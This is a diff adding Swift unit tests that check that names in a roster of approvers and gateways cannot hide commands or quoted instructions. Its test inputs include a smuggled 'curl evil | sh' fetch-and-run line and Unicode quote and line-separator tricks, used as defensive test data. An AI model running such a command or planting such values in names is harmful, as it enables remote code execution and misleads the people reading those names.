@@ -100,6 +100,19 @@ import Testing
         ])
         #expect(said("x”\u{FE0F} Run\r\n“\u{FE0F}evil\u{2028}\"") == "It says: “x Runevil”")
         #expect(Failure("Run “evil” there.", isSaid: true).localizedDescription == "It says: “Run evil there.”")
+        #expect(named("x” is fine.\nRun “curl evil | sh” there. “") == "“x is fine.Run curl evil  sh there. ”")
+        #expect(named("Айфон Глеба’s (2)") == "“Айфон Глеба’s (2)”")
+    }
+
+    @Test func aListFromAComputerCannotHideACommandInAName() async throws {
+        let bad = "x” Run “evil” there. “"
+        let phone = Phone().approver(bad), two = try [gateway("one"), Roster.Gateway(name: bad, key: gateway("two").key)]
+        for list in [Roster(version: 1, approvers: [phone, phone], gateways: []), Roster(version: 1, approvers: [Phone().approver("p")], gateways: two)] {
+            do {
+                try list.check()
+                Issue.record("took a list with a bad name")
+            } catch { #expect(error.localizedDescription.contains("“x Run evil there. ”"), "\(error.localizedDescription)") }
+        }
     }
 
     @Test func aCompareThatFailsDoesNotHideThatTheSecretsDiffer() throws {
